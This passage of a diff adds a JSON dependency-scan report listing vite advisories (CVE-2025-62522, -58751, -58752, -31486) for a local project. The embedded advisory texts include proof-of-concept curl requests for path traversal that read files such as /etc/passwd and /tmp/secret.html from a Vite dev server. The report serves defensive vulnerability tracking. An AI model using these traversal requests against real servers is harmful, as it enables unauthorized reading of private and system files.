+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/10/GHSA-93m4-6634-74q7/GHSA-93m4-6634-74q7.json",
+              "last_known_affected_version_range": "<= 7.0.7"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "6.0.0"
+                  },
+                  {
+                    "fixed": "6.4.1"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/10/GHSA-93m4-6634-74q7/GHSA-93m4-6634-74q7.json",
+              "last_known_affected_version_range": "<= 6.4.0"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "2.9.18"
+                  },
+                  {
+                    "fixed": "5.4.21"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/10/GHSA-93m4-6634-74q7/GHSA-93m4-6634-74q7.json",
+              "last_known_affected_version_range": "< 3.0.0"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "3.2.9"
+                  },
+                  {
+                    "fixed": "5.4.21"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/10/GHSA-93m4-6634-74q7/GHSA-93m4-6634-74q7.json",
+              "last_known_affected_version_range": "< 4.0.0"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "4.5.3"
+                  },
+                  {
+                    "fixed": "5.4.21"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/10/GHSA-93m4-6634-74q7/GHSA-93m4-6634-74q7.json",
+              "last_known_affected_version_range": "< 5.0.0"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "5.2.6"
+                  },
+                  {
+                    "fixed": "5.4.21"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/10/GHSA-93m4-6634-74q7/GHSA-93m4-6634-74q7.json",
+              "last_known_affected_version_range": "<= 5.4.20"
+            }
+          }
+        ],
+        "references": [
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/security/advisories/GHSA-93m4-6634-74q7"
+          },
+          {
+            "type": "ADVISORY",
+            "url": "https://nvd.nist.gov/vuln/detail/CVE-2025-62522"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/commit/f479cc57c425ed41ceb434fecebd63931b1ed4ed"
+          },
+          {
+            "type": "PACKAGE",
+            "url": "https://github.com/vitejs/vite"
+          }
+        ],
+        "published": "2025-10-20T19:54:28Z",
+        "modified": "2025-10-21T14:51:26Z",
+        "withdrawn": null,
+        "aliases": [
+          "CVE-2025-62522"
+        ],
+        "database_specific": {
+          "github_reviewed_at": "2025-10-20T19:54:28Z",
+          "github_reviewed": true,
+          "cwe_ids": [
+            "CWE-22"
+          ],
+          "nvd_published_at": "2025-10-20T20:15:37Z",
+          "severity": "MODERATE"
+        }
+      },
+      "is_vulnerable": true,
+      "affected_version_range": ">=7.1.0<7.1.11, >=7.0.0<7.0.8, >=6.0.0<6.4.1, >=2.9.18<5.4.21, >=3.2.9<5.4.21, >=4.5.3<5.4.21, >=5.2.6<5.4.21",
+      "severity_score": 0.0,
+      "cvss_score": null,
+      "exploit_available": false
+    },
+    {
+      "dependency": {
+        "name": "vite",
+        "version": "^6.2.4",
+        "package_manager": "npm",
+        "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/package.json",
+        "line_number": 0,
+        "is_direct": true,
+        "is_dev_dependency": true
+      },
+      "vulnerability": {
+        "vuln_id": "GHSA-g4jq-h2w9-997c",
+        "summary": "Vite middleware may serve files starting with the same name with the public directory",
+        "details": "### Summary\nFiles starting with the same name with the public directory were served bypassing the `server.fs` settings.\n\n### Impact\nOnly apps that match the following conditions are affected:\n\n- explicitly exposes the Vite dev server to the network (using --host or [`server.host` config option](https://vitejs.dev/config/server-options.html#server-host))\n- uses [the public directory feature](https://vite.dev/guide/assets.html#the-public-directory) (enabled by default)\n- a symlink exists in the public directory\n\n### Details\nThe [servePublicMiddleware](https://github.com/vitejs/vite/blob/9719497adec4ad5ead21cafa19a324bb1d480194/packages/vite/src/node/server/middlewares/static.ts#L79) function is in charge of serving public files from the server. It returns the [viteServePublicMiddleware](https://github.com/vitejs/vite/blob/9719497adec4ad5ead21cafa19a324bb1d480194/packages/vite/src/node/server/middlewares/static.ts#L106) function which runs the needed tests and serves the page. The viteServePublicMiddleware function [checks if the publicFiles variable is defined](https://github.com/vitejs/vite/blob/9719497adec4ad5ead21cafa19a324bb1d480194/packages/vite/src/node/server/middlewares/static.ts#L111), and then uses it to determine if the requested page is public. In the case that the publicFiles is undefined, the code will treat the requested page as a public page, and go on with the serving function. [publicFiles may be undefined if there is a symbolic link anywhere inside the public directory](https://github.com/vitejs/vite/blob/9719497adec4ad5ead21cafa19a324bb1d480194/packages/vite/src/node/publicDir.ts#L21). In that case, every requested page will be passed to the public serving function. The serving function is based on the [sirv](https://github.com/lukeed/sirv) library. Vite patches the library to add the possibility to test loading access to pages, but when the public page middleware [disables this functionality](https://github.com/vitejs/vite/blob/9719497adec4ad5ead21cafa19a324bb1d480194/packages/vite/src/node/server/middlewares/static.ts#L89) since public pages are meant to be available always, regardless of whether they are in the allow or deny list.\n\nIn the case of public pages, the serving function is [provided with the path to the public directory](https://github.com/vitejs/vite/blob/9719497adec4ad5ead21cafa19a324bb1d480194/packages/vite/src/node/server/middlewares/static.ts#L85) as a root directory. The code of the sirv library [uses the join function to get the full path to the requested file](https://github.com/lukeed/sirv/blob/d061616827dd32d53b61ec9530c9445c8f592620/packages/sirv/index.mjs#L42). For example, if the public directory is \"/www/public\", and the requested file is \"myfile\", the code will join them to the string \"/www/public/myfile\". The code will then pass this string to the normalize function. Afterwards, the code will [use the string's startsWith function](https://github.com/lukeed/sirv/blob/d061616827dd32d53b61ec9530c9445c8f592620/packages/sirv/index.mjs#L43) to determine whether the created path is within the given directory or not. Only if it is, it will be served.\n\nSince [sirv trims the trailing slash of the public directory](https://github.com/lukeed/sirv/blob/d061616827dd32d53b61ec9530c9445c8f592620/packages/sirv/index.mjs#L119), the string's startsWith function may return true even if the created path is not within the public directory. For example, if the server's root is at \"/www\", and the public directory is at \"/www/p\", if the created path will be \"/www/private.txt\", the startsWith function will still return true, because the string \"/www/private.txt\" starts with\u00a0 \"/www/p\". To achieve this, the attacker will use \"..\" to ask for the file \"../private.txt\". The code will then join it to the \"/www/p\" string, and will receive \"/www/p/../private.txt\". Then, the normalize function will return \"/www/private.txt\", which will then be passed to the startsWith function, which will return true, and the processing of the page will continue without checking the deny list (since this is the public directory middleware which doesn't check that).\n\n### PoC\nExecute the following shell commands:\n\n```\nnpm  create  vite@latest\ncd vite-project/\nmkdir p\ncd p\nln -s a b\ncd ..\necho  'import path from \"node:path\"; import { defineConfig } from \"vite\"; export default defineConfig({publicDir: path.resolve(__dirname, \"p/\"), server: {fs: {deny: [path.resolve(__dirname, \"private.txt\")]}}})' > vite.config.js\necho  \"secret\" > private.txt\nnpm install\nnpm run dev\n```\n\nThen, in a different shell, run the following command:\n\n`curl -v --path-as-is 'http://localhost:5173/private.txt'`\n\nYou will receive a 403 HTTP Response,\u00a0 because private.txt is denied.\n\nNow in the same shell run the following command:\n\n`curl -v --path-as-is 'http://localhost:5173/../private.txt'`\n\nYou will receive the contents of private.txt.\n\n### Related links\n- https://github.com/lukeed/sirv/commit/f0113f3f8266328d804ee808f763a3c11f8997eb",
+        "severity": [
+          {
+            "type": "CVSS_V4",
+            "score": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:P/VC:L/VI:N/VA:N/SC:N/SI:N/SA:N"
+          }
+        ],
+        "affected_packages": [
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "7.1.0"
+                  },
+                  {
+                    "fixed": "7.1.5"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/09/GHSA-g4jq-h2w9-997c/GHSA-g4jq-h2w9-997c.json",
+              "last_known_affected_version_range": "<= 7.1.4"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "7.0.0"
+                  },
+                  {
+                    "fixed": "7.0.7"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/09/GHSA-g4jq-h2w9-997c/GHSA-g4jq-h2w9-997c.json",
+              "last_known_affected_version_range": "<= 7.0.6"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "6.0.0"
+                  },
+                  {
+                    "fixed": "6.3.6"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/09/GHSA-g4jq-h2w9-997c/GHSA-g4jq-h2w9-997c.json",
+              "last_known_affected_version_range": "<= 6.3.5"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "0"
+                  },
+                  {
+                    "fixed": "5.4.20"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/09/GHSA-g4jq-h2w9-997c/GHSA-g4jq-h2w9-997c.json",
+              "last_known_affected_version_range": "<= 5.4.19"
+            }
+          }
+        ],
+        "references": [
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/security/advisories/GHSA-g4jq-h2w9-997c"
+          },
+          {
+            "type": "ADVISORY",
+            "url": "https://nvd.nist.gov/vuln/detail/CVE-2025-58751"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/lukeed/sirv/commit/f0113f3f8266328d804ee808f763a3c11f8997eb"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/commit/09f2b52e8d5907f26602653caf41b3a56692600d"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/commit/4f1c35bcbb5830290c694aa14b6789e07450f069"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/commit/63e2a5d232218f3f8d852056751e609a5367aaec"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/commit/e11d24008b97d4ca731ecc1a3b95260a6d12e7e0"
+          },
+          {
+            "type": "PACKAGE",
+            "url": "https://github.com/vitejs/vite"
+          }
+        ],
+        "published": "2025-09-09T20:55:56Z",
+        "modified": "2025-09-09T21:42:24.933704Z",
+        "withdrawn": null,
+        "aliases": [
+          "CVE-2025-58751"
+        ],
+        "database_specific": {
+          "github_reviewed_at": "2025-09-09T20:55:56Z",
+          "github_reviewed": true,
+          "cwe_ids": [
+            "CWE-200",
+            "CWE-22",
+            "CWE-284"
+          ],
+          "nvd_published_at": "2025-09-08T23:15:36Z",
+          "severity": "LOW"
+        }
+      },
+      "is_vulnerable": true,
+      "affected_version_range": ">=7.1.0<7.1.5, >=7.0.0<7.0.7, >=6.0.0<6.3.6, >=0<5.4.20",
+      "severity_score": 0.0,
+      "cvss_score": null,
+      "exploit_available": false
+    },
+    {
+      "dependency": {
+        "name": "vite",
+        "version": "^6.2.4",
+        "package_manager": "npm",
+        "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/package.json",
+        "line_number": 0,
+        "is_direct": true,
+        "is_dev_dependency": true
+      },
+      "vulnerability": {
+        "vuln_id": "GHSA-jqfw-vq24-v9c3",
+        "summary": "Vite's `server.fs` settings were not applied to HTML files",
+        "details": "### Summary\nAny HTML files on the machine were served regardless of the `server.fs` settings.\n\n### Impact\n\nOnly apps that match the following conditions are affected:\n\n- explicitly exposes the Vite dev server to the network (using --host or [server.host config option](https://vitejs.dev/config/server-options.html#server-host))\n- `appType: 'spa'` (default) or `appType: 'mpa'` is used\n\nThis vulnerability also affects the preview server. The preview server allowed HTML files not under the output directory to be served.\n\n### Details\nThe [serveStaticMiddleware](https://github.com/vitejs/vite/blob/9719497adec4ad5ead21cafa19a324bb1d480194/packages/vite/src/node/server/middlewares/static.ts#L123) function is in charge of serving static files from the server. It returns the [viteServeStaticMiddleware](https://github.com/vitejs/vite/blob/9719497adec4ad5ead21cafa19a324bb1d480194/packages/vite/src/node/server/middlewares/static.ts#L136) function which runs the needed tests and serves the page. The viteServeStaticMiddleware function [checks if the extension of the requested file is \".html\"](https://github.com/vitejs/vite/blob/9719497adec4ad5ead21cafa19a324bb1d480194/packages/vite/src/node/server/middlewares/static.ts#L144). If so, it doesn't serve the page. Instead, the server will go on to the next middlewares, in this case [htmlFallbackMiddleware](https://github.com/vitejs/vite/blob/9719497adec4ad5ead21cafa19a324bb1d480194/packages/vite/src/node/server/middlewares/htmlFallback.ts#L14), and then to [indexHtmlMiddleware](https://github.com/vitejs/vite/blob/9719497adec4ad5ead21cafa19a324bb1d480194/packages/vite/src/node/server/middlewares/indexHtml.ts#L438). These middlewares don't perform any test against allow or deny rules, and they don't make sure that the accessed file is in the root directory of the server. They just find the file and send back its contents to the client.\n\n### PoC\nExecute the following shell commands:\n\n```\nnpm  create  vite@latest\ncd vite-project/\necho  \"secret\" > /tmp/secret.html\nnpm install\nnpm run dev\n```\n\nThen, in a different shell, run the following command:\n\n`curl  -v  --path-as-is  'http://localhost:5173/../../../../../../../../../../../tmp/secret.html'`\n\nThe contents of /tmp/secret.html will be returned.\n\nThis will also work for HTML files that are in the root directory of the project, but are in the deny list (or not in the allow list). Test that by stopping the running server (CTRL+C), and running the following commands in the server's shell:\n\n```\necho  'import path from \"node:path\"; import { defineConfig } from \"vite\"; export default defineConfig({server: {fs: {deny: [path.resolve(__dirname, \"secret_files/*\")]}}})'  >  [vite.config.js](http://vite.config.js)\nmkdir secret_files\necho \"secret txt\" > secret_files/secret.txt\necho \"secret html\" > secret_files/secret.html\nnpm run dev\n\n```\n\nThen, in a different shell, run the following command:\n\n`curl  -v  --path-as-is  'http://localhost:5173/secret_files/secret.txt'`\n\nYou will receive a 403 HTTP Response,\u00a0 because everything in the secret_files directory is denied.\n\nNow in the same shell run the following command:\n\n`curl  -v  --path-as-is  'http://localhost:5173/secret_files/secret.html'`\n\nYou will receive the contents of secret_files/secret.html.",
+        "severity": [
+          {
+            "type": "CVSS_V4",
+            "score": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:P/VC:L/VI:N/VA:N/SC:N/SI:N/SA:N"
+          }
+        ],
+        "affected_packages": [
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "7.1.0"
+                  },
+                  {
+                    "fixed": "7.1.5"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/09/GHSA-jqfw-vq24-v9c3/GHSA-jqfw-vq24-v9c3.json",
+              "last_known_affected_version_range": "<= 7.1.4"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "7.0.0"
+                  },
+                  {
+                    "fixed": "7.0.7"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/09/GHSA-jqfw-vq24-v9c3/GHSA-jqfw-vq24-v9c3.json",
+              "last_known_affected_version_range": "<= 7.0.6"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "6.0.0"
+                  },
+                  {
+                    "fixed": "6.3.6"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/09/GHSA-jqfw-vq24-v9c3/GHSA-jqfw-vq24-v9c3.json",
+              "last_known_affected_version_range": "<= 6.3.5"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "0"
+                  },
+                  {
+                    "fixed": "5.4.20"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/09/GHSA-jqfw-vq24-v9c3/GHSA-jqfw-vq24-v9c3.json",
+              "last_known_affected_version_range": "<= 5.4.19"
+            }
+          }
+        ],
+        "references": [
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/security/advisories/GHSA-jqfw-vq24-v9c3"
+          },
+          {
+            "type": "ADVISORY",
+            "url": "https://nvd.nist.gov/vuln/detail/CVE-2025-58752"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/commit/0ab19ea9fcb66f544328f442cf6e70f7c0528d5f"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/commit/14015d794f69accba68798bd0e15135bc51c9c1e"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/commit/482000f57f56fe6ff2e905305100cfe03043ddea"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/commit/6f01ff4fe072bcfcd4e2a84811772b818cd51fe6"
+          },
+          {
+            "type": "PACKAGE",
+            "url": "https://github.com/vitejs/vite"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/blob/v7.1.5/packages/vite/CHANGELOG.md"
+          }
+        ],
+        "published": "2025-09-09T20:54:42Z",
+        "modified": "2025-09-09T21:42:25.007022Z",
+        "withdrawn": null,
+        "aliases": [
+          "CVE-2025-58752"
+        ],
+        "database_specific": {
+          "github_reviewed_at": "2025-09-09T20:54:42Z",
+          "github_reviewed": true,
+          "cwe_ids": [
+            "CWE-200",
+            "CWE-23",
+            "CWE-284"
+          ],
+          "nvd_published_at": "2025-09-08T23:15:36Z",
+          "severity": "LOW"
+        }
+      },
+      "is_vulnerable": true,
+      "affected_version_range": ">=7.1.0<7.1.5, >=7.0.0<7.0.7, >=6.0.0<6.3.6, >=0<5.4.20",
+      "severity_score": 0.0,
+      "cvss_score": null,
+      "exploit_available": false
+    },
+    {
+      "dependency": {
+        "name": "vite",
+        "version": "^6.2.4",
+        "package_manager": "npm",
+        "file_path": "/Users/kushalkhemka/Downloads/Holdout3011/Software Stack_A2/Software Stack PHP 2/package.json",
+        "line_number": 0,
+        "is_direct": true,
+        "is_dev_dependency": true
+      },
+      "vulnerability": {
+        "vuln_id": "GHSA-xcj6-pq6g-qj4x",
+        "summary": "Vite allows server.fs.deny to be bypassed with .svg or relative paths",
+        "details": "### Summary\n\nThe contents of arbitrary files can be returned to the browser.\n\n### Impact\n\nOnly apps explicitly exposing the Vite dev server to the network (using --host or [server.host config option](https://vitejs.dev/config/server-options.html#server-host)) are affected.\n\n### Details\n\n#### `.svg`\n\nRequests ending with `.svg` are loaded at this line.\nhttps://github.com/vitejs/vite/blob/037f801075ec35bb6e52145d659f71a23813c48f/packages/vite/src/node/plugins/asset.ts#L285-L290\nBy adding `?.svg` with `?.wasm?init` or with `sec-fetch-dest: script` header, the restriction was able to bypass.\n\nThis bypass is only possible if the file is smaller than [`build.assetsInlineLimit`](https://vite.dev/config/build-options.html#build-assetsinlinelimit) (default: 4kB) and when using Vite 6.0+.\n\n#### relative paths\n\nThe check was applied before the id normalization. This allowed requests to bypass with relative paths (e.g. `../../`).\n\n### PoC\n\n```bash\nnpm create vite@latest\ncd vite-project/\nnpm install\nnpm run dev\n```\n\nsend request to read `etc/passwd`\n\n```bash\ncurl 'http://127.0.0.1:5173/etc/passwd?.svg?.wasm?init'\n```\n\n```bash\ncurl 'http://127.0.0.1:5173/@fs/x/x/x/vite-project/?/../../../../../etc/passwd?import&?raw'\n```",
+        "severity": [
+          {
+            "type": "CVSS_V3",
+            "score": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:U/C:H/I:N/A:N"
+          }
+        ],
+        "affected_packages": [
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "6.2.0"
+                  },
+                  {
+                    "fixed": "6.2.5"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/04/GHSA-xcj6-pq6g-qj4x/GHSA-xcj6-pq6g-qj4x.json"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "6.1.0"
+                  },
+                  {
+                    "fixed": "6.1.4"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/04/GHSA-xcj6-pq6g-qj4x/GHSA-xcj6-pq6g-qj4x.json"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "6.0.0"
+                  },
+                  {
+                    "fixed": "6.0.14"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/04/GHSA-xcj6-pq6g-qj4x/GHSA-xcj6-pq6g-qj4x.json"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "5.0.0"
+                  },
+                  {
+                    "fixed": "5.4.17"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/04/GHSA-xcj6-pq6g-qj4x/GHSA-xcj6-pq6g-qj4x.json"
+            }
+          },
+          {
+            "package": {
+              "name": "vite",
+              "ecosystem": "npm",
+              "purl": "pkg:npm/vite"
+            },
+            "ranges": [
+              {
+                "type": "SEMVER",
+                "events": [
+                  {
+                    "introduced": "0"
+                  },
+                  {
+                    "fixed": "4.5.12"
+                  }
+                ]
+              }
+            ],
+            "database_specific": {
+              "source": "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/04/GHSA-xcj6-pq6g-qj4x/GHSA-xcj6-pq6g-qj4x.json"
+            }
+          }
+        ],
+        "references": [
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/security/advisories/GHSA-xcj6-pq6g-qj4x"
+          },
+          {
+            "type": "ADVISORY",
+            "url": "https://nvd.nist.gov/vuln/detail/CVE-2025-31486"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/commit/62d7e81ee189d65899bb65f3263ddbd85247b647"
+          },
+          {
+            "type": "PACKAGE",
+            "url": "https://github.com/vitejs/vite"
+          },
+          {
+            "type": "WEB",
+            "url": "https://github.com/vitejs/vite/blob/037f801075ec35bb6e52145d659f71a23813c48f/packages/vite/src/node/plugins/asset.ts#L285-L290"
+          }
+        ],
+        "published": "2025-04-04T14:20:05Z",
+        "modified": "2025-04-30T17:26:53Z",
+        "withdrawn": null,
+        "aliases": [
+          "CVE-2025-31486"
+        ],
+        "database_specific": {
+          "github_reviewed_at": "2025-04-04T14:20:05Z",
+          "github_reviewed": true,
+          "cwe_ids": [
+            "CWE-200",
+            "CWE-284"
+          ],
+          "nvd_published_at": "2025-04-03T19:15:39Z",
+          "severity": "MODERATE"
+        }
+      },
+      "is_vulnerable": true,
+      "affected_version_range": ">=6.2.0<6.2.5, >=6.1.0<6.1.4, >=6.0.0<6.0.14, >=5.0.0<5.4.17, >=0<4.5.12",
+      "severity_score": 0.0,
+      "cvss_score": null,
+      "exploit_available": false
+    }
+  ]
+}
